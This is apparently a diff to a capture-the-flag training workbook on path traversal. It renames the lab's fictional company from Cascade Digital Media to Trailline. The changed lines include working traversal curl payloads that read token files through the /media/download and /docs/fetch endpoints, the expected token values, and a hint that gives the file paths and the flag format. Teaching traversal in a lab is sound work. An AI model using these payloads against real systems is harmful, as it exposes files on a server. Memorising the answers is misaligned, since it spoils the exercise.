@@ -1,4 +1,4 @@
-# Cascade Digital Media - Traversal Scavenger Hunt
+# Trailline - Traversal Scavenger Hunt
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `web-1-8-traversal-scavenger-hunt/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **Cascade Digital Media - Traversal Scavenger Hunt** in the platform
+- [ ] Launched **Trailline - Traversal Scavenger Hunt** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **40 minutes** · Difficulty: **intermediate**
@@ -21,7 +21,7 @@
 
 ## Scenario
 
-Cascade Digital Media operates a content management platform used by their
+Trailline operates a content management platform used by their
 marketing and engineering teams. The platform provides media downloads,
 internal documentation, and report exports through three separate endpoints.
 
@@ -77,7 +77,7 @@ Expected: `200`
 **Extract token 1 via /media/download traversal**
 
 ```bash
-curl -s 'http://<target>/media/download?asset=../../../opt/cascade/token1.txt'
+curl -s 'http://<target>/media/download?asset=../../../opt/trailline/token1.txt'
 ```
 
 Expected: `sc4v3ng3`
@@ -85,7 +85,7 @@ Expected: `sc4v3ng3`
 **Extract token 2 via /docs/fetch traversal**
 
 ```bash
-curl -s 'http://<target>/docs/fetch?doc=../../var/cascade/token2.txt'
+curl -s 'http://<target>/docs/fetch?doc=../../var/trailline/token2.txt'
 ```
 
 Expected: `p4th`
@@ -130,8 +130,8 @@ works, then hunt for token files in /opt, /var, and /root.
 <details><summary>Hint 3 (unlocks after 35 minutes)</summary>
 
 Token 1 is accessed via the /media/download endpoint - traverse up to
-reach /opt/cascade/token1.txt. Token 2 is via /docs/fetch - traverse
-to /var/cascade/token2.txt. Token 3 is via /api/export - traverse to
+reach /opt/trailline/token1.txt. Token 2 is via /docs/fetch - traverse
+to /var/trailline/token2.txt. Token 3 is via /api/export - traverse to
 /root/token3.txt. Combine them as OCR{token1_token2_token3}.
 
 </details>
